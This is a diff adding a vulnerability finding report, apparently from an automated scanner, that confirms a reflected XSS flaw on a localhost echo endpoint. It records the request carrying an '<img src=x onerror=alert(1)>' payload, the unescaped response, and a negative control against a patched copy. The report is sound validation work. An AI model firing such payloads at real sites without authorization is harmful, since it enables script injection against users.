@@ -1,0 +1,20 @@
+# SCOPEHOUND claim c-6 — xss-reflected
+severity: Medium   status: Validated
+surface : http://127.0.0.1:8081/echo
+text    : Echo endpoint reflects msg without encoding (injection lands verbatim).
+verifier: repro + negative + positive all survived (patched target did not reproduce the marker)
+
+## Independent re-run by the Verifier
+  request: GET http://127.0.0.1:8081/echo?msg=%3Cimg%20src%3Dx%20onerror%3Dalert(1)%3E
+  response status : 200
+  marker '<img src=x onerror=alert(1)>' in body: YES (validated)
+  evidence (first 500 chars of body):
+    echo: <img src=x onerror=alert(1)>
+  body_sha256: 40fe798626f2cfa90b02a917ee16245555d749dc3c4d116a9224b23d0365bbf5
+
+## Negative control — same path on the patched sibling (:8083)
+  request: GET http://127.0.0.1:8083/echo?msg=%3Cimg%20src%3Dx%20onerror%3Dalert(1)%3E
+  marker present in patched response: NO -> PASS  (expected: NO)
+  evidence (first 300 chars of patched body):
+    echo: &lt;img src=x onerror=alert(1)&gt;
+  positive control: probe of /healthz on the patched sibling returned HTTP 200 with no marker => PASS
